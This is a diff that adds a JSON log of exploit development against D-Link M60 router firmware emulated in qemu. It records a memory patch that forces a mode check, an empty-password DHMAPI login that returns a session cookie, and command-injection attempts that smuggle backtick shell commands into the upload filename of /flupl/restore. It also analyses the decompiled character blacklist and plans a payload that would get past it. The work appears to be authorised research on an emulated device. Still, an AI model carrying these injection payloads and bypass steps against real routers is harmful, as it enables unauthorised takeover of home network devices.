@@ -1,0 +1,31 @@
+{
+  "schema": "dlink-m60-memharness-dhmapi-login/1",
+  "authorization": "user explicitly allowed memory harness for mode/session; not counted as authentic unauthenticated exploit evidence",
+  "target": "M60 httpd 1.20.B02, qemu-aarch64 chroot runtime with csmanuds (no /dev/mtd2)",
+  "patch": {
+    "guest_base": "0x5500000000",
+    "anchor": "[%s] is not required in current mode @ guest 0xe65a8",
+    "patch_guest": "0x3ee50",
+    "before_hex": "fd7bb9a941d03bd5",
+    "after_hex": "00088052c0035fd6",
+    "meaning": "MOV W0,#0x40; RET — force sub_3EE50 (mode parser) to return WirelessRouter(64)",
+    "verification": "Guest base from qemu /proc/pid/maps; anchor found at host 0x55000e65a8; before/after read via /proc/<pid>/mem at 0x550003ee50"
+  },
+  "dhmapi_login": {
+    "request": "POST https://192.168.0.1/DHMAPI/ API-Action: Login; SOAP Login/Action=request; Username=Admin; empty LoginPassword/Captcha/SaltHash",
+    "before_patch": "HTTP 400; httpd log [Login] is not required in current mode[] for this model",
+    "after_patch": "HTTP 200; LoginResult OK; returns Challenge, Cookie (24 chars), PublicKey, Crypto SHA256",
+    "example_cookie": "9veZ6iqqWDbcd8zsy5otoHjp (from one run; ephemeral)"
+  },
+  "gate_after_cookie": {
+    "GET /flupl/restore": "HTTP/1.1 500 Internal Server Error (changed from HTTP/1.1 0, so uid passed session gate; GET method then errors)",
+    "benign_multipart_POST /flupl/restore": "HTTP/1.1 202 Accepted",
+    "note": "confirmed handler reached; 202 is async/stage accept"
+  },
+  "exploit_attempts": {
+    "with_spaces": "filename=}`touch /tmp/m60_flupl_pwn`{ -> 202 Accepted, marker absent; httpd log shows chmod /var/usb/Cx.bin missing file initially; after creating /tmp/usb (for /var/usb symlink) still no marker",
+    "decompiler": "sub_34C90 line751: strpbrk(v19, ';&| ><') includes literal space; line754 strips ../; line750 does strrchr(47) then basename; so space-containing public PoC may be truncated by this build",
+    "spacefree": "filename=`touch\\$IFSx` -> 202 Accepted, no /x marker; /tmp/usb/C directory created but no uploaded file found",
+    "conclusion": "Memory harness has unlocked DHMAPI Login and produced a uid cookie accepted by /flupl/restore. Full command injection is not yet confirmed; need an upload payload that survives the blacklist/basename handling (or identify the file-upload field/route nuance)."
+  }
+}
